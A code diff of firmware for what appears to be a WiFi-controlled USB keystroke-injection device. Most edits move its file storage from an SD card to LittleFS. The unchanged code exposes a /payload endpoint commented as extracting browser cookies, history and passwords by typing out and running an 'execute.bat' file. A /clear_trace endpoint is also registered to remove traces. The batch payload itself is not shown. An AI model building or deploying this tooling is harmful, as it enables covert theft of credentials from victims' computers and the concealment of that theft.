@@ -1,10 +1,9 @@
 #include <Arduino.h>
 #include <WiFi.h>
-#include <SD.h>
 #include <FS.h>
 #include "web_content.h"
 #include "exescript.h"
-#include "storage/storage_wrapper.h"
+#include <LittleFS.h>
 
 #include "wifi_server.h"
 
@@ -84,7 +83,7 @@ void handleFolderRequest(const String &folderPath)
 {
     String decodedFolderPath = urlDecode(folderPath);
     String folderStructure;
-    File folder = SD.open(decodedFolderPath);
+    File folder = LittleFS.open(decodedFolderPath);
     if (!folder || !folder.isDirectory()) // If not found, return 404 error
     {
         server.send(404, "text/plain", "Folder not found");
@@ -123,7 +122,7 @@ void handleFolderRequest(const String &folderPath)
 void handleFileRequest(const String &filePath)
 {
     String decodedFilePath = urlDecode(filePath);
-    File file = SD.open(decodedFilePath);
+    File file = LittleFS.open(decodedFilePath);
     if (!file || file.isDirectory()) // If not found, return 404 error
     {
         server.send(404, "text/plain", "File not found");
@@ -181,24 +180,6 @@ void handleExecuteFileRequest()
 void handleRestartRequest()
 {
     Keyboard.end();
-    eject_storage();
-}
-
-void handleMountStorage()
-{
-    Keyboard.end();
-    // Kill SDcard storage initiated by wifi_server.cpp
-    if (SD.begin(10))
-    {
-        SD.end();
-    }
-    // Kill leftover connections, If any
-    SPI.end();
-    delay(100);
-    server.sendHeader("Location", "/", true);
-    server.send(302, "text/plain", "");
-    // Initialize SDcard storage at /sd & Start MSC
-    mount_storage();
 }
 
 // Extract browser cookies, history and passwords
@@ -215,7 +196,6 @@ void handlePayloadRequest()
     write("execute.bat", 5, 1);
     delay(2000);
     check_delay = true;
-    handleMountStorage();
 }
 
 void handleClearTraceRequest()
@@ -239,8 +219,6 @@ void setup_WiFi()
     WiFi.softAP(ssid, password);
     delay(100);
 
-    SD.begin(10);
-
     server.on("/", handleRootRequest);
     server.on("/folder", []()
               {
@@ -253,7 +231,6 @@ void setup_WiFi()
     server.on("/execute_function", HTTP_POST, handleExecuteFileRequest);
     server.on("/payload", handlePayloadRequest);
     server.on("/restart", handleRestartRequest);
-    server.on("/mount_sd", handleMountStorage);
     server.on("/clear_trace", handleClearTraceRequest);
     server.onNotFound([]()
                       { server.send(404, "text/plain", "Not found"); });
